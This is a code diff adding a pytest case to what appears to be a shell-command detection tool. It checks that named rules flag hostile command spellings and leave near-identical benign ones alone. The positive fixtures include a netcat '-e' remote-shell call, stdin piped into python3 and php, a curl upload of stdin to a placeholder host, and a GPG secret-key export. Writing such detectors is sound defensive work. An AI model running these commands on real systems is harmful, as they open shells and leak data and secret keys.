@@ -150,6 +150,26 @@ def test_composed_snippets_use_the_same_native_tree(checked_client: _CheckedClie
         assert preview.results[1].result and preview.results[1].result.status != "match"
 
 
+@pytest.mark.parametrize(("name", "positive", "negative"), (
+    ("netcat_exec_calls", "nc -e fixture.invalid peer.invalid 1234", "nc -s -e peer.invalid 1234"),
+    ("stdin_interpreter_links", "cat input | python3", "cat input | python3 -m fixture"),
+    ("stdin_interpreter_links", "cat input | php -d flag=0", "cat input | php -r 'true;'"),
+    ("curl_binary_stdin_links", "cat input | curl --data-binary @- https://fixture.invalid",
+     "cat input | curl --data-binary @example https://fixture.invalid"),
+    ("gpg_secret_export_links", "gpg --armor --export-secret-keys fixture | wc -c",
+     "gpg --armor --export fixture | wc -c"),
+    ("php_inline_links", "php -r 'true;' | wc -c", "php -f fixture | wc -c"),
+))
+def test_registered_call_spelling(checked_client: _CheckedClient, name: str, positive: str, negative: str) -> None:
+    from codebench_pipeline.rules_registration_config import read_snippet_library
+
+    when, _ = read_snippet_library().bind(f"snip_{name}.size() > 0", "ast", {name})
+    result = checked_client.preview(when, (
+        EvaluationInput(id="positive", command=positive), EvaluationInput(id="negative", command=negative),
+    ))
+    assert [r.result.status if r.result else None for r in result.results] == ["match", "no_match"]
+
+
 def _capture_and_review(client: BashguardClient, tmp_path: Path, fixture_case: str) -> None:
     train = Corpus(
         split="train", digest=_DIGEST,
